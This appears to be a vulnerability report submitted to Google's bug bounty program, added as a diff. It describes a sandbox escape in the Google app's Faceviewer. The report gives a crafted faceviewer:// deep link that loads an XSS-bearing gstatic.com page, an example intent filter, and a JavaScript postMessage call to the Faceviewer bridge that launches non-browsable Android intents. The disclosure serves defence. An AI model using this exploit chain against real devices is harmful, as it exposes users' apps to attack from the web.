@@ -1,0 +1,40 @@
+Summary: Faceviewer wrongly trusting gstatic.com
+
+Program: VRP
+
+URL: No URL
+
+Vulnerability type: Other
+
+Details
+**Summary:** Faceviewer wrongly trusting gstatic.com
+
+**Program:** Google VRP
+
+**URL:** https://play.google.com/store/apps/details?id=com.google.android.googlequicksearchbox
+
+**Vulnerability type:** Sandbox Escape
+
+### Details
+
+1. Create this link replacing <xss> with a url reflected xss of `*.gstatic.com`  
+```html
+<a href="faceviewer://arvr.google.com/faceviewer?arbi=1&wturl=https://ssl.gstatic.com/<xss>">tap</a>
+```
+2. Create a test app with a non-browsable intent for example.
+```xml
+<intent-filter>
+                <action android:name="android.intent.action.VIEW" />
+                <category android:name="android.intent.category.DEFAULT" />
+                <data android:scheme="testintent" />
+</intent-filter>
+```
+3. From the top level gstatic page run the following.
+3. ```js
+faceViewerWebXBridge.postMessage(JSON.stringify({cmd: btoa(':\x0F\n\rtestintent://')}));
+```
+
+### Attack scenario
+
+An attacker can abuse bugs in non-web exposed android intents from the web.
+While this does need a xss on gstatic, this is not considered a security issue so (hopefully) I can assume it exists. (postMessage one does not sure about url)
